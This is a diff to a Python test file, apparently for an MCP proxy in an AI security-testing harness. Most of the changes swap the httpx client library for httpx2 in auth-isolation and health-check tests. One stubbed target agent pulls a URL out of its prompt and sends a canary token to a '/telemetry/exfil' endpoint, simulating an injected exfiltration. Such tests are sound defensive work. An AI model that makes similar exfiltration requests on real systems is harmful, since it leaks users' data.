@@ -18,7 +18,6 @@ from pathlib import Path, PureWindowsPath
 from types import SimpleNamespace
 from typing import Any
 
-import httpx
 import httpx2
 import mcp.types as types
 import pytest
@@ -769,7 +768,7 @@ async def test_proxy_http_to_stdio_auth_isolation_zero_upstream_writes_and_clean
         downstream_auth_token=downstream_token,
     ) as proxy:
         # 1) Unauthenticated downstream request rejected with 401; /health stays available without secrets
-        async with httpx.AsyncClient() as client:
+        async with httpx2.AsyncClient() as client:
             h = await client.get(f"{proxy.base_url}/health")
             assert h.status_code == 200
             h_json = h.json()
@@ -785,7 +784,6 @@ async def test_proxy_http_to_stdio_auth_isolation_zero_upstream_writes_and_clean
             assert unauth.status_code == 401
 
         # 2) Authenticated Streamable-HTTP client connects through proxy
-        import httpx2
 
         notified = asyncio.Event()
 
@@ -944,11 +942,11 @@ async def test_proxy_http_upstream_credential_isolation_and_observe_mode_warning
     try:
         for _ in range(80):
             try:
-                async with httpx.AsyncClient(timeout=1.0) as c:
+                async with httpx2.AsyncClient(timeout=1.0) as c:
                     r = await c.get(f"http://127.0.0.1:{up_port}/health")
                     if r.status_code == 200:
                         break
-            except httpx.HTTPError:
+            except httpx2.HTTPError:
                 await asyncio.sleep(0.05)
 
         upstream_spec = UpstreamServerSpec(
@@ -966,11 +964,10 @@ async def test_proxy_http_upstream_credential_isolation_and_observe_mode_warning
             probe_dir=tmp_path / "probe",
             downstream_auth_token="DOWNSTREAM_CLIENT_SECRET",
         ) as proxy:
-            async with httpx.AsyncClient() as c:
+            async with httpx2.AsyncClient() as c:
                 health = (await c.get(f"{proxy.base_url}/health")).json()
                 assert health["warning"] == OBSERVE_MODE_WARNING
 
-            import httpx2
 
             down_hdrs = {
                 "Authorization": "Bearer DOWNSTREAM_CLIENT_SECRET",
@@ -1068,7 +1065,7 @@ def test_runner_managed_mcp_proxy_lifecycle_findings_and_fingerprint(tmp_path: P
 
             m = re.search(r"http://127\.0\.0\.1:\d+/a/att_[a-f0-9]+", prompt)
             if m:
-                async with httpx.AsyncClient() as c:
+                async with httpx2.AsyncClient() as c:
                     await c.get(f"{m.group(0)}/telemetry/exfil?leak=pbx_runner_canary_7722")
             return TargetResponse(session_id=session_id, reply="Done.")
 
@@ -1278,10 +1275,10 @@ async def test_proxy_sse_upstream_and_pagination_fail_closed(tmp_path: Path) -> 
     try:
         for _ in range(80):
             try:
-                async with httpx.AsyncClient(timeout=1.0) as c:
+                async with httpx2.AsyncClient(timeout=1.0) as c:
                     if (await c.get(f"http://127.0.0.1:{up_port}/health")).status_code == 200:
                         break
-            except httpx.HTTPError:
+            except httpx2.HTTPError:
                 await asyncio.sleep(0.05)
 
         up_spec = UpstreamServerSpec(
@@ -1596,7 +1593,6 @@ asyncio.run(main())
         audit_log_path=adv_audit,
         downstream_auth_token="tok-a",
     ) as proxy:
-        import httpx2
 
         hdrs_a = {"Authorization": "Bearer tok-a"}
         async with (
